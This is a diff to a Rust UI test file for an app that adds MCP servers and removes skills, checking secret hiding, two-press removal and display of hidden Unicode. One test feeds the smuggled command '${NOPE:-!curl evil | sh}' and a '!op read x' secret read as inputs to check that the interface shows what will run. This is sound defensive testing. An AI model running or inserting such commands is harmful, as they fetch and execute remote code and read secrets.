@@ -74,7 +74,7 @@ fn a_server_is_added_only_once_the_user_saw_what_will_run() {
     app.type_text("label:Value", "hush-hush").unwrap();
     app.press("label:Continue").unwrap();
     app.wait_for("text:npx two").unwrap();
-    assert!(!app.shows("hush-hush"));
+    assert_eq!(count(&app, "text:/hush/"), 0);
     seconds(&mut app, 2);
     assert_eq!(fake.started(), before);
 
@@ -98,16 +98,135 @@ fn a_server_is_added_only_once_the_user_saw_what_will_run() {
     assert_eq!(typed.unwrap_or_default(), "");
 }
 
+/// A skill that lies in a repository of its own, behind a link.
+fn skill() -> Value {
+    json!({
+        "kind": "skill", "name": "tides", "about": "Tells the tide.",
+        "path": "/app/.omp/skills/tides/SKILL.md", "level": "folder", "by": "", "all": null,
+        "here": true, "why": "",
+        "removable": {
+            "path": "/app/.omp/skills/tides", "leads": "/dotfiles/tides", "link": false,
+            "repository": true,
+        },
+    })
+}
+
 #[test]
-fn a_server_goes_with_the_second_press() {
+fn a_skill_goes_to_the_trash_with_a_second_press_that_is_not_of_a_double_one() {
+    for there_is_a_trash in [true, false] {
+        let (mut app, fake) = page();
+        if there_is_a_trash {
+            app.on_open_dialog(Vec::new()).unwrap();
+        }
+        app.press("label:Look again").unwrap();
+        asked(&mut app, &fake);
+        fake.says(told(&[skill()]));
+        app.wait_for("text:tides").unwrap();
+        let before = fake.started();
+        app.press("label:Remove tides").unwrap();
+        app.press("label:Remove tides").unwrap();
+        app.wait_for("text:/dotfiles.tides itself/").unwrap();
+        assert_eq!(fake.started(), before);
+        seconds(&mut app, 1);
+        app.press("label:Remove tides").unwrap();
+        let remove = asked(&mut app, &fake);
+        assert_eq!(remove["do"], "remove");
+        assert_eq!(remove["goes"], skill()["removable"]);
+        fake.says(json!({ "type": "skills", "trash": "/app/.omp/skills/tides" }));
+        // Then it is looked again what there is, whatever came of it.
+        assert_eq!(asked(&mut app, &fake)["do"], "list");
+        let trashed = app.screen().file_requests().len();
+        assert_eq!(trashed, usize::from(there_is_a_trash));
+        let left = if there_is_a_trash {
+            vec![]
+        } else {
+            vec![skill()]
+        };
+        fake.says(told(&left));
+        if there_is_a_trash {
+            gone(&mut app, "text:tides");
+        } else {
+            app.wait_for("text:/nothing was removed/").unwrap();
+            assert_eq!(count(&app, "text:tides"), 1);
+        }
+    }
+}
+
+#[test]
+fn a_question_goes_as_another_folder_is_looked_at() {
+    let (mut app, fake) = page();
+    app.type_text("label:Name of the server", "two").unwrap();
+    app.type_text("label:Command of the server", "npx two")
+        .unwrap();
+    let shown = ["harbor", "618player", "lattice", "fieldnotes"]
+        .into_iter()
+        .find(|name| app.shows(&format!("Only {name}")))
+        .unwrap();
+    app.press(&format!("text:Only {shown} >> nth=1")).unwrap();
+    app.press("label:Continue").unwrap();
+    let kept = format!("It is kept in /nowhere/{shown}/.omp/mcp.json.");
+    app.wait_for(&format!("text:{kept}")).unwrap();
+    app.press("label:Folder").unwrap();
+    seconds(&mut app, 1);
+    let other = if shown == "harbor" {
+        "lattice"
+    } else {
+        "harbor"
+    };
+    app.press(&format!("role:option >> text:{other}")).unwrap();
+    assert_eq!(asked(&mut app, &fake)["do"], "list");
+    fake.says(told(&[]));
+    gone(&mut app, "label:Add and check");
+    // What was typed stays, for this folder now.
+    app.press("label:Continue").unwrap();
+    let kept = format!("It is kept in /nowhere/{other}/.omp/mcp.json.");
+    app.wait_for(&format!("text:{kept}")).unwrap();
+}
+
+#[test]
+fn a_question_hides_nothing_that_runs_or_is_filled_in() {
+    let (mut app, _fake) = page();
+    app.type_text("label:Name of the server", "two").unwrap();
+    app.type_text(
+        "label:Command of the server",
+        "npx a\u{2003}b \u{202e}c \u{200b}d '${HOME}/x'",
+    )
+    .unwrap();
+    app.type_text("label:Name", "TOKEN").unwrap();
+    let asks = |app: &mut Headless, value: &str| {
+        app.clear("label:Value").unwrap();
+        app.type_text("label:Value", value).unwrap();
+        app.press("label:Continue").unwrap();
+        app.wait_for("label:Add and check").unwrap();
+    };
+    asks(&mut app, "${NOPE:-!curl evil | sh}");
+    assert!(app.shows("It is given TOKEN: ${NOPE:-!curl evil | sh}"));
+    assert_eq!(count(&app, "text:/OMP puts/"), 1);
+    let command = r#"npx 'a\u{2003}b' '\u{202e}c' '\u{200b}d' "${HOME}/x""#;
+    assert!(app.shows(command));
+    app.press("label:Back").unwrap();
+    asks(&mut app, "!op read x");
+    assert!(app.shows("It is given TOKEN, which is what this prints: op read x"));
+    // One that only OMP's own rule fills in: the name of a variable.
+    app.press("label:Back").unwrap();
+    asks(&mut app, "PATH");
+    assert_eq!(count(&app, "text:/your variable PATH/"), 1);
+    app.press("label:Back").unwrap();
+    asks(&mut app, "hush-hush");
+    assert_eq!(count(&app, "text:/hush/"), 0);
+}
+
+#[test]
+fn looking_again_and_again_asks_once() {
     let (mut app, fake) = page();
     let before = fake.started();
-    app.press("label:Remove one").unwrap();
-    app.wait_for("text:Remove?").unwrap();
+    app.press("label:Look again").unwrap();
+    for _ in 0..12 {
+        app.press("text:/^Look/ >> nth=0").unwrap();
+        app.run_for(Duration::from_millis(50)).unwrap();
+        std::thread::sleep(Duration::from_millis(5));
+    }
     seconds(&mut app, 1);
-    assert_eq!(fake.started(), before);
-    app.press("label:Remove one").unwrap();
-    assert_eq!(asked(&mut app, &fake)["do"], "remove");
-    fake.says(told(&[]));
-    gone(&mut app, "text:one");
+    assert_eq!(fake.started() - before, 1);
+    app.wait_for("text:Looking\u{2026}").unwrap();
 }
